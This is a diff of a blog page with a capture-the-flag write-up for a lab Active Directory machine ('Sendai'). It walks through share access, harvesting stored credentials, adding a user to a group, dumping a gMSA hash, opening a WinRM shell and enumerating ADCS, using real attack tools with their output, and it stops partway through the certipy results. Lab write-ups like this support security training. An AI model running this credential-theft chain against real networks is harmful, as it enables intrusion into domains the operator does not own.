-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>impacket-smbclient sendai.vl/&#x27;Elliot.Yates&#x27;:&#x27;Passw0rd@&#x27;@10.10.79.192</span><br><span class="line is-out">Impacket v0.12.0.dev1+20231114.165227.4b56c18a - Copyright 2023 Fortra</span><br><span class="line is-out"></span><br><span class="line is-out">Type help for list of commands</span><br><span class="line is-out"># shares</span><br><span class="line is-out">ADMIN$</span><br><span class="line is-out">C$</span><br><span class="line is-out">config</span><br><span class="line is-out">IPC$</span><br><span class="line is-out">NETLOGON</span><br><span class="line is-out">sendai</span><br><span class="line is-out">SYSVOL</span><br><span class="line is-out">Users</span><br><span class="line is-out"># use config</span><br><span class="line is-out"># ls</span><br><span class="line is-out">drw-rw-rw-          0  Sat Mar 16 12:46:35 2024 .</span><br><span class="line is-out">drw-rw-rw-          0  Wed Jul 19 10:11:25 2023 ..</span><br><span class="line is-out">-rw-rw-rw-         78  Tue Jul 11 08:57:10 2023 .sqlconfig</span><br><span class="line is-out"># get .sqlconfig</span><br><span class="line is-out">#</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>impacket-smbclient sendai.vl/&#x27;Elliot.Yates&#x27;:&#x27;Passw0rd@&#x27;@10.10.79.192</span>
+Impacket v0.12.0.dev1+20231114.165227.4b56c18a - Copyright 2023 Fortra
+
+Type help for list of commands
+# shares
+ADMIN$
+C$
+config
+IPC$
+NETLOGON
+sendai
+SYSVOL
+Users
+# use config
+# ls
+drw-rw-rw-          0  Sat Mar 16 12:46:35 2024 .
+drw-rw-rw-          0  Wed Jul 19 10:11:25 2023 ..
+-rw-rw-rw-         78  Tue Jul 11 08:57:10 2023 .sqlconfig
+# get .sqlconfig
+#</pre></div></figure>
 <p>Great, we obtained the MSSQL credentials for the user <code class="nb">sqlsvc</code>. However, from the Nmap scan, we don’t see MSSQL</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cat .sqlconfig</span><br><span class="line is-out">Server=dc.sendai.vl,1433;Database=prod;User Id=sqlsvc;Password=&lt;REDACTED&gt;;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cat .sqlconfig</span>
+Server=dc.sendai.vl,1433;Database=prod;User Id=sqlsvc;Password=&lt;REDACTED&gt;;</pre></div></figure>
 <h2 id="GenericALL"><a href="#GenericALL" class="headerlink" title="GenericALL"></a>GenericALL</h2><p>Let’s use bloodhound to get a better view of the network and what permissions our user has. I prefer to use BloodHound from CrackMapExec since it was integrated</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u &#x27;Elliot.Yates&#x27; -p &#x27;Passw0rd@&#x27; --bloodhound -ns 10.10.79.192 -c all</span><br></pre></td></tr></table></div></figure>
-<p>From BloodHound we can see that our user Elliot is a member of the Support group, which has GenericAll privileges to the OU <a href="mailto:&#x41;&#68;&#x4d;&#x53;&#x56;&#67;&#64;&#x53;&#x45;&#x4e;&#68;&#x41;&#73;&#46;&#86;&#76;">&#x41;&#68;&#x4d;&#x53;&#x56;&#67;&#64;&#x53;&#x45;&#x4e;&#68;&#x41;&#73;&#46;&#86;&#76;</a>. So We can simply add our user to the ADMSVC group</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>net rpc group addmem &quot;ADMSVC&quot; Elliot.Yates -U sendai.vl/Elliot.Yates -S sendai.vl</span><br><span class="line is-out">Password for [SENDAI.VL\Elliot.Yates]:</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme ldap sendai.vl -u &#x27;Elliot.Yates&#x27; -p &#x27;Passw0rd@&#x27; --bloodhound -ns 10.10.79.192 -c all</span></pre></div></figure>
+<p>From BloodHound we can see that our user Elliot is a member of the Support group, which has GenericAll privileges to the OU <a href="mailto:&#65;&#x44;&#77;&#83;&#86;&#x43;&#64;&#x53;&#x45;&#x4e;&#68;&#65;&#x49;&#46;&#86;&#x4c;">&#65;&#x44;&#77;&#83;&#86;&#x43;&#64;&#x53;&#x45;&#x4e;&#68;&#65;&#x49;&#46;&#86;&#x4c;</a>. So We can simply add our user to the ADMSVC group</p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>net rpc group addmem &quot;ADMSVC&quot; Elliot.Yates -U sendai.vl/Elliot.Yates -S sendai.vl</span>
+Password for [SENDAI.VL\Elliot.Yates]:</pre></div></figure>
 <h2 id="gMSA-Password"><a href="#gMSA-Password" class="headerlink" title="gMSA Password"></a>gMSA Password</h2><p>Now that we are a member of the <code class="nb">ADMSVC</code> group, we can retrieve the password for the GMSA MGTSVC, since MGTSVC is a Group Managed Service Account (the path is shown in BloodHound).<br>To do this, let’s use the <code class="nb">--gmsa</code> option in CrackMapExec</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u Elliot.Yates -p Passw0rd@ --gmsa</span><br><span class="line is-out">SMB         10.10.79.192    445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               [*] Getting GMSA Passwords</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               Account: mgtsvc$              NTLM: &lt;REDACTED&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme ldap sendai.vl -u Elliot.Yates -p Passw0rd@ --gmsa</span>
+SMB         10.10.79.192    445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)
+LDAP        10.10.79.192    636    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@
+LDAP        10.10.79.192    636    DC               [*] Getting GMSA Passwords
+LDAP        10.10.79.192    636    DC               Account: mgtsvc$              NTLM: &lt;REDACTED&gt;</pre></div></figure>
 <p>Indeed, we were able to retrieve the NTLM of the <code class="nb">mgtsvc$</code> account. Another tool we can use to get the gMSA password is <a target="_blank" rel="noopener" href="https://github.com/micahvandeusen/gMSADumper">gMSADumper</a></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>python3 ~/tools/windows/gMSADumper/gMSADumper.py -u Elliot.Yates -p Passw0rd@ -d sendai.vl</span><br><span class="line is-out">Users or groups who can read password for mgtsvc$:</span><br><span class="line is-out"> &gt; admsvc</span><br><span class="line is-out">mgtsvc$:::&lt;REDACTED&gt;</span><br><span class="line is-out">mgtsvc$:aes256-cts-hmac-sha1-96:be5110d4326bd89ee62efc63fd14bb7f9694a03fe03be55ec567a6adb120b3bc</span><br><span class="line is-out">mgtsvc$:aes128-cts-hmac-sha1-96:b99eaede7bb323c5a023dd6256feaf59</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>python3 ~/tools/windows/gMSADumper/gMSADumper.py -u Elliot.Yates -p Passw0rd@ -d sendai.vl</span>
+Users or groups who can read password for mgtsvc$:
+ &gt; admsvc
+mgtsvc$:::&lt;REDACTED&gt;
+mgtsvc$:aes256-cts-hmac-sha1-96:be5110d4326bd89ee62efc63fd14bb7f9694a03fe03be55ec567a6adb120b3bc
+mgtsvc$:aes128-cts-hmac-sha1-96:b99eaede7bb323c5a023dd6256feaf59</pre></div></figure>
 <p>Now that we have the NTLM hash, let’s connect via winrm</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme winrm sendai.vl -u &#x27;mgtsvc$&#x27; -H &lt;REDACTED&gt;</span><br><span class="line is-out">SMB         10.10.79.192    5985   DC               [*] Windows 10.0 Build 20348 (name:DC) (domain:sendai.vl)</span><br><span class="line is-out">HTTP        10.10.79.192    5985   DC               [*] http://10.10.79.192:5985/wsman</span><br><span class="line is-out">HTTP        10.10.79.192    5985   DC               [+] sendai.vl\mgtsvc$:&lt;REDACTED&gt; (Pwn3d!)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme winrm sendai.vl -u &#x27;mgtsvc$&#x27; -H &lt;REDACTED&gt;</span>
+SMB         10.10.79.192    5985   DC               [*] Windows 10.0 Build 20348 (name:DC) (domain:sendai.vl)
+HTTP        10.10.79.192    5985   DC               [*] http://10.10.79.192:5985/wsman
+HTTP        10.10.79.192    5985   DC               [+] sendai.vl\mgtsvc$:&lt;REDACTED&gt; (Pwn3d!)</pre></div></figure>
 <p>We have obtained the user flag 🚩🐈</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>evil-winrm -i sendai.vl -u &#x27;mgtsvc$&#x27; -H &lt;REDACTED&gt;</span><br><span class="line is-out"></span><br><span class="line is-out">Evil-WinRM shell v3.5</span><br><span class="line is-out"></span><br><span class="line is-out">Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine</span><br><span class="line is-out"></span><br><span class="line is-out">Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion</span><br><span class="line is-out"></span><br><span class="line is-out">Info: Establishing connection to remote endpoint</span><br><span class="line is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\Users\mgtsvc$\Documents&gt; </span>cat C:\user.txt</span><br><span class="line is-out">VL&#123;REDACTED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>evil-winrm -i sendai.vl -u &#x27;mgtsvc$&#x27; -H &lt;REDACTED&gt;</span>
+
+Evil-WinRM shell v3.5
+
+Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine
+
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+
+Info: Establishing connection to remote endpoint
+<span class="is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\Users\mgtsvc$\Documents&gt; </span>cat C:\user.txt</span>
+VL&#123;REDACTED&#125;</pre></div></figure>
 <h2 id="PrivEsc"><a href="#PrivEsc" class="headerlink" title="PrivEsc"></a>PrivEsc</h2><p>Let’s start our enumeration by running the <code class="nb">PrivescCheck.ps1</code> script</p>
-<figure class="highlight powershell is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\temp&gt; </span><span class="literal"></span><span class="built_in"></span>upload PrivescCheck.ps1</span><br><span class="line is-out"></span><br><span class="line is-out">Info: Uploading /home/serioton/vulnlab/sendai/writeup/sendai/PrivescCheck.ps1 to C:\temp\PrivescCheck.ps1</span><br><span class="line is-out"></span><br><span class="line is-out"><span class="keyword">Data</span>: <span class="number">220672</span> bytes of <span class="number">220672</span> bytes copied</span><br><span class="line is-out"></span><br><span class="line is-out">Info: Upload successful!</span><br><span class="line is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\temp&gt;</span><span class="literal"></span><span class="built_in"></span></span><br><span class="line is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\temp&gt; </span><span class="literal"></span><span class="built_in"></span>. .\PrivescCheck.ps1; <span class="built_in">Invoke-PrivescCheck</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight powershell is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\temp&gt; </span>upload PrivescCheck.ps1</span>
+
+Info: Uploading /home/serioton/vulnlab/sendai/writeup/sendai/PrivescCheck.ps1 to C:\temp\PrivescCheck.ps1
+
+Data: 220672 bytes of 220672 bytes copied
+
+Info: Upload successful!
+<span class="is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\temp&gt;</span></span>
+<span class="is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\temp&gt; </span>. .\PrivescCheck.ps1; Invoke-PrivescCheck</span></pre></div></figure>
 <p>It discovered the credentials of the user <code class="nb">clifford.davey</code></p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">...</span><br><span class="line">Name        : Support</span><br><span class="line">DisplayName :</span><br><span class="line">ImagePath   : C:\WINDOWS\helpdesk.exe -u clifford.davey -p &lt;REDACTED&gt; -k netsvcs</span><br><span class="line">User        : LocalSystem</span><br><span class="line">StartMode   : Automatic</span><br><span class="line">...</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>...
+Name        : Support
+DisplayName :
+ImagePath   : C:\WINDOWS\helpdesk.exe -u clifford.davey -p &lt;REDACTED&gt; -k netsvcs
+User        : LocalSystem
+StartMode   : Automatic
+...</pre></div></figure>
 <h3 id="ADCS"><a href="#ADCS" class="headerlink" title="ADCS"></a>ADCS</h3><p>Next, let’s do some ADCS enumeration using the <code class="nb">ADCS</code> module from CrackMapExec</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u Elliot.Yates -p &#x27;Passw0rd@&#x27; -M ADCS</span><br><span class="line is-out">SMB         10.10.79.192    445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">LDAP        10.10.79.192    389    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@</span><br><span class="line is-out">ADCS        10.10.79.192    389    DC               [*] Starting LDAP search with search filter &#x27;(objectClass=pKIEnrollmentService)&#x27;</span><br><span class="line is-out">ADCS                                                Found PKI Enrollment Server: dc.sendai.vl</span><br><span class="line is-out">ADCS                                                Found CN: sendai-DC-CA</span><br><span class="line is-out">ADCS                                                Found PKI Enrollment WebService: https://dc.sendai.vl/sendai-DC-CA_CES_Kerberos/service.svc/CES</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme ldap sendai.vl -u Elliot.Yates -p &#x27;Passw0rd@&#x27; -M ADCS</span>
+SMB         10.10.79.192    445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)
+LDAP        10.10.79.192    389    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@
+ADCS        10.10.79.192    389    DC               [*] Starting LDAP search with search filter &#x27;(objectClass=pKIEnrollmentService)&#x27;
+ADCS                                                Found PKI Enrollment Server: dc.sendai.vl
+ADCS                                                Found CN: sendai-DC-CA
+ADCS                                                Found PKI Enrollment WebService: https://dc.sendai.vl/sendai-DC-CA_CES_Kerberos/service.svc/CES</pre></div></figure>
 <p>As observed, ADCS is being utilized on the machine. We can then use <code class="nb">Certipy</code> with the <code class="nb">find</code> command to identify templates</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy find -u &#x27;clifford.davey&#x27; -p &#x27;&lt;REDACTED&gt;&#x27; -dc-ip 10.10.79.192 -dns-tcp -ns 10.10.79.192 -debug</span><br><span class="line is-out">Certipy v4.8.2 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[+] Authenticating to LDAP server</span><br><span class="line is-out">[+] Bound to ldaps://10.10.79.192:636 - ssl</span><br><span class="line is-out">[+] Default path: DC=sendai,DC=vl</span><br><span class="line is-out">[+] Configuration path: CN=Configuration,DC=sendai,DC=vl</span><br><span class="line is-out">[*] Finding certificate templates</span><br><span class="line is-out">[*] Found 34 certificate templates</span><br><span class="line is-out">[*] Finding certificate authorities</span><br><span class="line is-out">[*] Found 1 certificate authority</span><br><span class="line is-out">[*] Found 12 enabled certificate templates</span><br><span class="line is-out">[+] Trying to resolve &#x27;dc.sendai.vl&#x27; at &#x27;10.10.79.192&#x27;</span><br><span class="line is-out">[*] Trying to get CA configuration for &#x27;sendai-DC-CA&#x27; via CSRA</span><br><span class="line is-out">[+] Trying to get DCOM connection for: 10.10.79.192</span><br><span class="line is-out">[!] Got error while trying to get CA configuration for &#x27;sendai-DC-CA&#x27; via CSRA: CASessionError: code: 0x80070005 - E_ACCESSDENIED - General access denied error.</span><br><span class="line is-out">[*] Trying to get CA configuration for &#x27;sendai-DC-CA&#x27; via RRP</span><br><span class="line is-out">[!] Failed to connect to remote registry. Service should be starting now. Trying again...</span><br><span class="line is-out">[+] Connected to remote registry at &#x27;dc.sendai.vl&#x27; (10.10.79.192)</span><br><span class="line is-out">[*] Got CA configuration for &#x27;sendai-DC-CA&#x27;</span><br><span class="line is-out">[+] Resolved &#x27;dc.sendai.vl&#x27; from cache: 10.10.79.192</span><br><span class="line is-out">[+] Connecting to 10.10.79.192:80</span><br><span class="line is-out">[*] Saved BloodHound data to &#x27;20240317113517_Certipy.zip&#x27;. Drag and drop the file into the BloodHound GUI from @ly4k</span><br><span class="line is-out">[+] Adding Domain Computers to list of current user&#x27;s SIDs</span><br><span class="line is-out">[*] Saved text output to &#x27;20240317113517_Certipy.txt&#x27;</span><br><span class="line is-out">[*] Saved JSON output to &#x27;20240317113517_Certipy.json&#x27;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy find -u &#x27;clifford.davey&#x27; -p &#x27;&lt;REDACTED&gt;&#x27; -dc-ip 10.10.79.192 -dns-tcp -ns 10.10.79.192 -debug</span>
+Certipy v4.8.2 - by Oliver Lyak (ly4k)
+
+[+] Authenticating to LDAP server
+[+] Bound to ldaps://10.10.79.192:636 - ssl
+[+] Default path: DC=sendai,DC=vl
+[+] Configuration path: CN=Configuration,DC=sendai,DC=vl
+[*] Finding certificate templates
+[*] Found 34 certificate templates
+[*] Finding certificate authorities
+[*] Found 1 certificate authority
+[*] Found 12 enabled certificate templates
